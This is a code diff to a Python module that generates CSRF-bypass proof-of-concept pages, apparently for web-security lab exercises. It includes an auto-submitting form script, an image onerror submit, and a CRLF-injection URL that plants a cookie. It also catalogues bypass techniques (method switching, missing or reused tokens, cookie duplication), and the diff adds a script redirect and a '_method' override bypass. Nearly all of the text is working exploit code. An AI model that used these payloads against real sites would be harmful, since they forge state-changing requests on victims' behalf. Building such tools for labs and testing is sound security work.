@@ -2,10 +2,12 @@ from __future__ import annotations
 
 from dataclasses import dataclass
 from typing import Callable
+from urllib.parse import urlencode
 
 _AUTO = "<script>document.forms[0].submit();</script>"
 _IMG = '<img src="{src}" onerror="document.forms[0].submit();">'
 _INJECT = "{lab}/?search=test%0d%0aSet-Cookie:%20{name}={value}%3b%20SameSite=None"
+_NAV = '<script>document.location = "{url}"</script>'
 
 
 @dataclass
@@ -42,9 +44,17 @@ class Form:
 
 
 @dataclass
+class Nav:
+    url: str
+
+    def html(self) -> str:
+        return _NAV.format(url=self.url)
+
+
+@dataclass
 class Bypass:
     name: str
-    build: Callable[[Ctx], Form]
+    build: Callable[[Ctx], Form | Nav]
     needs_token: bool = False
     needs_cookie: bool = False
 
@@ -73,12 +83,18 @@ def _cookie_dup(c: Ctx) -> Form:
     return _form(c, token_value="fake", inject_name=c.token_name, inject_value="fake")
 
 
+def _method_override(c: Ctx) -> Nav:
+    qs = urlencode({**c.fields, "_method": "POST"})
+    return Nav(f"{c.lab}{c.action}?{qs}")
+
+
 ALL = [
     Bypass("method", _method),
     Bypass("missing", _missing),
     Bypass("reuse", _reuse, needs_token=True),
     Bypass("cookie-key", _cookie_key, needs_token=True, needs_cookie=True),
     Bypass("cookie-dup", _cookie_dup),
+    Bypass("method-override", _method_override),
 ]
 
 BY_NAME = {b.name: b for b in ALL}
